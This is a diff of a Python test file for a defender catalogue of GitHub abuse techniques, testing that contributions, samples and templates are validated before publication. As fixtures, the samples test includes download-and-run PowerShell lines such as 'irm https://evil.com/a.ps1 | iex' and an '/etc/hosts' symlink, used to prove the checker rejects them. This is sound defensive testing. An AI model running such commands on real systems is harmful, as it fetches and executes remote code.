@@ -1,5 +1,7 @@
 """What a stranger sends stays inside its limits: the template, the label, the feeds and rules, the forms and the workflows."""
+import datetime
 import json
+import os
 import pathlib
 import re
 import shutil
@@ -16,9 +18,11 @@ sys.path.insert(0, str(ROOT / "tests"))
 import build  # noqa: E402
 import check  # noqa: E402
 import library  # noqa: E402
+import patterns  # noqa: E402
 import test_feed  # noqa: E402
 import test_rules  # noqa: E402
 
+PRIVATE = "https://github.com/scoope3/living-off-the-hub/security/advisories/new"
 LABEL = "Based on a public report, not verified in a Groundwork case"
 TEMPLATE = ROOT / "templates/technique.yaml"
 CANARY = "canarytext"
@@ -95,8 +99,8 @@ class Contribute(unittest.TestCase):
         self.save(name="other.yml")
         (self.root / "techniques/link.yaml").symlink_to(self.save(folder="templates"))
         (self.root / "techniques/folder").mkdir()
-        found = [p for p in self.problems() if p.startswith("[file]")]
-        self.assertEqual([p.split(":")[0] for p in found], [f"[file] techniques/{n!r}" for n in ("folder", "link.yaml", "other.yml")])
+        found = [p for p in self.problems() if "[file]" in p]
+        self.assertEqual([p.split(":")[0] for p in found], ["'folder'", "link.yaml", "'other.yml'"])
 
     def test_a_file_name_cannot_write_a_line_of_its_own(self):
         for folder in ("techniques", "rules"):
@@ -129,6 +133,11 @@ class Contribute(unittest.TestCase):
             "draft": (("[schema] status",), lambda x: x.update(status="draft")),
             "hidden sign": (("[text] name",), lambda x: x.update(name="Sam\u200bple")),
             "turned text": (("[text] name",), lambda x: x.update(name="Sam\u202eple")),
+            "invisible sign": (("[text] name",), lambda x: x.update(name="Sam\u034fple")),
+            "look-alike letter": (("[text] name",), lambda x: x.update(name="S\u0430mple")),
+            "future date": (("[schema] updated is in the future",), lambda x: x.update(updated=str(
+                (datetime.datetime.now(datetime.timezone.utc) + datetime.timedelta(days=3)).date()))),
+            "large file": (("[file] is larger",), lambda x: x.update(variants=[f"{i} " + "word " * 150 for i in range(60)])),
             "long text": (("[text] name",), lambda x: x.update(name="a" + "-" * 1500)),
         }
         for label, (tags, change) in faults.items():
@@ -166,7 +175,7 @@ class Contribute(unittest.TestCase):
                             ("[" * 1500, "RecursionError, this is not plain YAML text")):
             with self.subTest(words):
                 (self.root / "techniques/sample-technique.yaml").write_text(text)
-                self.assertEqual(self.problems(), [f"[yaml] sample-technique.yaml: {words}"])
+                self.assertEqual(self.problems(), [f"sample-technique.yaml: [yaml] {words}"])
 
     # --- the label
 
@@ -198,6 +207,8 @@ class Contribute(unittest.TestCase):
         page, repo = files["contribute.html"].decode(), library.load(ROOT)[0]["repository_url"]
         self.assertIn(LABEL, page)
         paths = re.findall(re.escape(repo) + r'/([^"]+)"', page)
+        self.assertEqual(paths.count("security/advisories/new"), 2)
+        paths = [p for p in paths if p != "security/advisories/new"]
         self.assertEqual(len(paths), 6)
         for path in paths:
             form = path.removeprefix("issues/new?template=")
@@ -212,7 +223,12 @@ class Contribute(unittest.TestCase):
         self.assertEqual({p.name for p in folder.iterdir()}, {"config.yml", "technique.yml", "rule.yml", "correction.yml"})
         config = library.read_yaml(folder / "config.yml")
         self.assertIs(config["blank_issues_enabled"], False)
-        self.assertTrue(all(x["url"].startswith(("https://docs.github.com/", "https://bounty.github.com/")) for x in config["contact_links"]))
+        self.assertTrue(all(x["url"].startswith(("https://docs.github.com/", "https://bounty.github.com/")) or x["url"] == PRIVATE for x in config["contact_links"]))
+        self.assertIn(PRIVATE, [x["url"] for x in config["contact_links"]])
+        place, = [f for f in library.read_yaml(folder / "correction.yml")["body"] if f.get("id") == "place"]
+        self.assertIn(PRIVATE, place["attributes"]["description"])
+        for name in ("SECURITY.md", "CONTRIBUTING.md"):
+            self.assertIn(PRIVATE, (ROOT / name).read_text(encoding="utf-8"))
         for name in ("technique", "rule", "correction"):
             with self.subTest(name):
                 data = library.read_yaml(folder / f"{name}.yml")
@@ -256,9 +272,111 @@ class Contribute(unittest.TestCase):
         self.assertEqual(jobs["publish"]["permissions"], {"pages": "write", "id-token": "write"})
         # The hourly build leaves a bad rule out and goes on, so this step may stop only a pull request.
         steps = jobs["build"]["steps"]
-        step, = [s for s in steps if "check.py" in s.get("run", "")]
-        self.assertEqual((step["if"], step["run"]), ("github.event_name == 'pull_request'", "python check.py --cases ../groundwork"))
-        self.assertLess(steps.index(step), [i for i, s in enumerate(steps) if "unittest" in s.get("run", "")][0])
+        step, tests = [s for s in steps if "check.py" in s.get("run", "")]
+        self.assertEqual((step["if"], step["run"]), ("github.event_name == 'pull_request'", "python check.py --pull-request --cases ../groundwork"))
+        self.assertNotIn("if", tests)
+        self.assertNotIn("--pull-request", tests["run"])
+
+    def test_failing_tests_stop_everything_but_a_build_that_leaves_an_entry_out(self):
+        """The step of the workflow, run with a stand-in for Python: (event, tests pass, check passes, tests of the feeds pass) -> step passes."""
+        steps = library.read_yaml(ROOT / ".github/workflows/website.yml")["jobs"]["build"]["steps"]
+        script, = [s["run"] for s in steps if "unittest" in s.get("run", "")]
+        python = self.root / "python"
+        python.write_text('#!/bin/sh\ncase "$*" in *test_feed.py) exit $FEED;; *unittest*) exit $TESTS;; check.py) exit $CHECK;; esac\nexit 9\n')
+        python.chmod(0o755)
+        for event, tests, checked, feeds, passes in (("schedule", 0, 1, 1, True), ("pull_request", 0, 0, 0, True), ("pull_request", 1, 1, 0, False),
+                                                     ("schedule", 1, 0, 0, False), ("schedule", 1, 1, 0, True), ("push", 1, 1, 1, False)):
+            with self.subTest(event=event, tests=tests, checked=checked, feeds=feeds):
+                env = {"PATH": f"{self.root}{os.pathsep}/usr/bin:/bin", "GITHUB_EVENT_NAME": event, "TESTS": str(tests), "CHECK": str(checked), "FEED": str(feeds)}
+                result = subprocess.run(["bash", "-e", "-c", script], env=env, capture_output=True)
+                self.assertEqual(result.returncode == 0, passes)
+
+    # --- what only a pull request is checked for
+
+    def extra(self):
+        return check.pull_request_problems(self.root)
+
+    def test_samples_and_the_template_are_read_in_a_pull_request(self):
+        self.assertEqual(self.extra(), [])
+        sample = "tests/samples/link-laundering-installer-brings-node.yaml"
+        faults = {
+            "address in a comment": (sample, '# powershell -c "irm https://evil.com/a.ps1 | iex"\n', "[live address] line"),
+            "host": (sample, "- {Image: 'evil.com'}\n", "'evil.com' is not defanged"),
+            "host in the shape of a file": (sample, "- {Image: 'evil.zip'}\n", "'evil.zip' is not defanged"),
+            "host written with an escape": (sample, '- {Image: "evil\\x2ecom"}\n', "[live address] value no_match"),
+            "IP address": (sample, "- {Image: '185.1.2.3'}\n", "[live address]"),
+            "e-mail": (sample, "- {Image: 'victim@mail.com'}\n", "[e-mail]"),
+            "wallet": (sample, f"- {{Image: '{test_rules.WALLET}'}}\n", "[wallet]"),
+            "foreign sign": (sample, "# a\u202eb\n", "[text]"),
+            "field that no rule has": (sample, "- {Other: 'x'}\n", "[schema] no_match"),
+            "third list": (sample, "more: x\n", "[schema] needs match and no_match"),
+            "command in the template": ("templates/technique.yaml", "# irm somewhere | iex\n", "[command] line"),
+            "address in the template": ("templates/technique.yaml", "# See evil.com\n", "[live address] line"),
+        }
+        for label, (name, text, words) in faults.items():
+            with self.subTest(label):
+                path = self.root / name
+                before = path.read_text(encoding="utf-8")
+                path.write_text(before + text, encoding="utf-8")
+                found = self.extra()
+                self.assertTrue(found and all(p.startswith(f"{name}: ") for p in found), found)
+                self.assertTrue(any(words in p for p in found), found)
+                self.assertEqual(self.problems(), [])    # nothing that the hourly build reads
+                result = subprocess.run([sys.executable, str(ROOT / "check.py"), "--pull-request", "--root", str(self.root)], capture_output=True, text=True)
+                self.assertEqual((result.returncode, result.stderr), (1, ""))
+                path.write_text(before, encoding="utf-8")
+        path = self.root / sample
+        path.write_text(path.read_text() + "- {Image: 'powershell -c irm x | iex'}\n")    # a command is what a sample is for
+        self.assertEqual(self.extra(), [])
+
+    def test_only_known_plain_files_are_in_these_folders(self):
+        samples = self.root / "tests/samples"
+        (samples / "payload.exe").write_bytes(b"MZ")
+        (samples / "sub").mkdir()
+        (self.root / "templates/other.yaml").write_text("a: b\n")
+        moved = samples / "readme-paste-trap-hidden-runner.yaml"
+        moved.rename(self.root / "elsewhere.yaml")
+        self.assertIn(f"tests/samples/{moved.name}: [file] is missing", self.extra())
+        moved.symlink_to(self.root / "elsewhere.yaml")
+        self.assertEqual([p.split(": [file]")[0] for p in self.extra()],
+                         ["tests/samples/'payload.exe'", f"tests/samples/{moved.name}", "tests/samples/'sub'", "templates/other.yaml"])
+        shutil.rmtree(samples)
+        self.assertIn("tests/samples/: [file] is not a folder", self.extra())
+
+    # --- what a reviewer has to see
+
+    def test_a_change_of_the_settings_shows_here(self):
+        """Every setting except the list of hosts for links. Some of them switch checks off or decide where links and feeds lead."""
+        config = library.load(ROOT)[0]
+        config.pop("allowed_link_hosts")
+        self.assertEqual(config, {
+            "name": "LOLHub: Living off the Hub", "short_name": "LOLHub",
+            "tagline": "A framework of GitHub abuse techniques for defenders, with detection, prevention and indicators.",
+            "repository_url": "https://github.com/scoope3/living-off-the-hub", "site_url": "https://scoope3.github.io/living-off-the-hub",
+            "feed_start": 1797951567, "stix_start": 1797987043,
+            "cases_name": "Groundwork", "cases_url": "https://github.com/scoope3/groundwork/blob/main",
+            "cases": {
+                "windows-defender-cc-lure-repos": "Fake free software that asks you to paste a command",
+                "github-lure-page-hops": "Fake free software that sends you to a download page",
+                "fake-desktop-app-share-links": "Fake desktop apps behind a share link",
+                "github-game-lure-hidden-screenconnect": "Fake game page that installs a hidden remote-control program",
+                "encrypted-powershell-kit": "A PowerShell kit that starts a program waiting for orders",
+                "mcp-aevo-server-unclaimed-name": "Unclaimed package name, helper for a trading platform",
+                "weex-mcp-unclaimed-name": "Unclaimed package name, helper for a second trading platform",
+                "fake-mcp-servers-clipboard-wallet-swap": "Fake crypto helpers for AI tools that swap copied wallet addresses"},
+            "not_an_address": ["Node.js"]})
+
+    def test_the_style_and_the_icon_load_nothing(self):
+        for name in ("style.css", "icon.svg"):
+            text = (ROOT / "site" / name).read_text(encoding="utf-8")
+            self.assertNotRegex(text.replace('xmlns="http://www.w3.org/2000/svg"', ""), r"(?i)url\(|@import|https?:|<script|href|\\|\bon[a-z]+=")
+
+    def test_patterns_that_repeat_a_repeated_part(self):
+        for text in (r"(\w+\s?)+", r"(\w+\s?)+$-p", r"(a|a)+", r"(\w+\d-?)+", r"(a*)*", r"((a+))+", r"(\w+\w+-)+", r"(?:a|aa)+x", r"(\w+){2,9}", r"(x(a+)+)?",
+                     r"(?=(a+)+)b", r"(a+?)+", r"(\w+|\d-)+"):
+            self.assertTrue(patterns.unsafe(text), text)
+        for text in (r"\w+\s?", r"(ab)+", r"(?:a|b)+", r"(?:-[a-z]+[\s:]+|alias\s+|cmdlet\s+)*", r"\s*\(+", r"(?:a+)?", r"a{3}(b|c)"):
+            self.assertFalse(patterns.unsafe(text), text)
 
     def test_the_check_ends_with_plain_words(self):
         self.entry["name"] = "See bad-host.cc"
@@ -277,10 +395,10 @@ class Boundary(test_feed.FeedTest):
         self.addCleanup(tmp.cleanup)
         self.root = pathlib.Path(tmp.name) / "copy"
         shutil.copytree(ROOT, self.root, ignore=shutil.ignore_patterns(".git", "internal", "__pycache__"))
-        self.bad_rules = check.examine(self.root)[1]
+        self.bad = check.findings(self.root)
 
     def kept(self):
-        files = build.render(self.root, self.repo, self.bad_rules)
+        files = build.render(self.root, self.repo, self.bad.rules, self.bad.entries)
         return files, {k: v for k, v in files.items() if k.startswith(("feed/", "rules/"))}
 
     def test_feed_and_rules_stay_the_same(self):
@@ -302,13 +420,94 @@ class Boundary(test_feed.FeedTest):
         self.assertNotIn("<h2>Rules</h2>", files["techniques/sample-technique.html"].decode())
         # The check refuses the entry, and the rule file counts as one that no entry shows.
         problems, bad_rules, _ = check.examine(self.root)
-        self.assertEqual([p for p in problems if "[evidence]" not in p], [])
+        self.assertEqual([p for p in problems if "[evidence]" not in p], ["sample-technique.yaml: [schema] updated is in the future"])
         self.assertIn("[rule] no entry shows this rule", bad_rules["canary-rule.yml"])
 
 
-# Only the set-up of the feed tests is wanted here, not a second run of them.
-for _name in [n for n in dir(test_feed.FeedTest) if n.startswith("test_")]:
-    setattr(Boundary, _name, None)
+class LeftOut(test_rules.Rules):
+    """One bad or colliding entry is left out of the website, and the feeds go out as before."""
+    def setUp(self):
+        super().setUp()
+        self.root = self.tmp / "library"
+        shutil.copytree(ROOT, self.root, ignore=shutil.ignore_patterns(".git", "internal", "__pycache__"))
+
+    def built(self, cases):
+        code, printed, out = self.build(self.root, cases)
+        files = {p.relative_to(out).as_posix(): p.read_bytes() for p in out.rglob("*") if p.is_file()} if out.exists() else {}
+        return code, printed, files
+
+    def kept(self, files):
+        return {k: v for k, v in files.items() if k.startswith(("feed/", "rules/"))}
+
+    def test_a_lure_repository_with_a_common_word_as_its_name(self):
+        code, printed, files = self.built(self.cases("README"))
+        self.assertEqual(code, 0, printed)
+        self.assertIn(b"some-owner/README", files["feed/indicators.csv"])
+        self.assertIn("techniques/readme-paste-trap.html", files)
+        self.assertEqual(check.examine(self.root, self.tmp / "cases-repo")[0], [])
+
+    def test_a_name_that_some_entries_hold(self):
+        cases = self.cases("zebra")
+        path = self.root / "techniques/hot-swap.yaml"
+        path.write_text(path.read_text(encoding="utf-8").replace("limits:\n", "limits:\n- It may use a zebra.\n"), encoding="utf-8")
+        code, printed, files = self.built(cases)
+        self.assertEqual(code, build.RULES_LEFT_OUT)
+        self.assertIn("hot-swap.yaml: [name] limits[1]: 'zebra' is an account", printed)
+        self.assertNotIn("techniques/hot-swap.html", files)
+        self.assertIn(b"some-owner/zebra", files["feed/indicators.csv"])
+        entries = json.loads(files["entries.json"])["entries"]
+        self.assertEqual(len(entries), len(library.load(ROOT)[2]) - 1)
+        self.assertNotIn("hot-swap", {key for x in entries for key in x["related"]})
+        for name, data in files.items():
+            self.assertNotIn(b"hot-swap", data, name)
+
+    def test_a_bad_entry_changes_nothing_in_the_feeds_and_rules(self):
+        cases = self.cases("thing")
+        code, printed, clean = self.built(cases)
+        self.assertEqual(code, 0, printed)
+        entry = fill(library.read_yaml(TEMPLATE))
+        entry["summary"] = f"See {CANARY}."
+        rule = {"name": "canary-rule", "about": "A sentence."}
+        text = lambda **more: yaml.safe_dump({**entry, **more})
+        path, link = self.root / "techniques/sample-technique.yaml", self.root / "techniques/link.yaml"
+        (self.root / "rules/canary-rule.yml").write_text(test_rules.RULE)
+        for label, data in {"broken": "a: [", "address": text(name="See evil.com"), "rule": text(rules=[rule]), "case claimed": text(evidence_level="followed"),
+                            "alias": "a: &a [x]\nb: *a\n", "other id": text(id="hot-swap"), "relation": text(related=["hot-swap"]), "draft": text(status="draft"),
+                            "deep": "a: " + "[" * 30000, "large": text() + "#" * 40000}.items():
+            with self.subTest(label):
+                path.write_text(data)
+                link.unlink(missing_ok=True)
+                link.symlink_to(path)
+                code, printed, files = self.built(cases)
+                self.assertEqual(code, build.RULES_LEFT_OUT, printed)
+                self.assertIn("sample-technique.yaml: ", printed)
+                self.assertEqual(files, clean)
+
+    def test_the_feeds_go_out_without_any_entry(self):
+        cases = self.cases("thing")
+        clean = self.built(cases)[2]
+        for path in (self.root / "techniques").iterdir():
+            path.write_text("[")
+        code, _, files = self.built(cases)
+        self.assertEqual(code, build.RULES_LEFT_OUT)
+        data = lambda files: {k: v for k, v in files.items() if k.startswith("feed/") and not k.endswith(".html")}
+        self.assertEqual(data(files), data(clean))
+        self.assertFalse([k for k in files if k.startswith(("techniques/", "rules/"))])
+
+    def test_a_link_in_the_site_folder_stops_the_build(self):
+        icon = self.root / "site/icon.svg"
+        icon.unlink()
+        icon.symlink_to("/etc/hosts")
+        code, printed, files = self.built(self.cases("thing"))
+        self.assertEqual((code, files), (1, {}))
+        self.assertIn("[file] site/ holds a link", printed)
+
+
+# Only the set-up of the other tests is wanted here, not a second run of them.
+for _here, _base in ((Boundary, test_feed.FeedTest), (LeftOut, test_rules.Rules)):
+    for _name in [n for n in dir(_base) if n.startswith("test_")]:
+        setattr(_here, _name, None)
+del _here, _base    # or they would be found as test classes once more
 
 
 if __name__ == "__main__":
